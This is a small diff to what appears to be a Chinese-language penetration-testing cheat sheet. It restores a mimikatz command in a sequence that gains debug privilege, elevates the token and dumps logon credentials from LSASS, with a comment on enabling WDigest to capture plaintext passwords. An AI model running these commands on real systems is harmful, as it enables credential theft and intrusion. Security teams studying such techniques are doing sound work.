@@ -6,7 +6,7 @@
 ```
 # 管理员/SYSTEM权限，先提权
 mimikatz # privilege::debug
-mimikatz # token:<REDACTED>
+mimikatz # token::elevate
 mimikatz # sekurlsa::logonpasswords          # 抓LSASS中登录凭据(明文+NTLM)
 
 # Win10/2012R2+默认不存明文，开启WDigest后重启/重登可抓明文
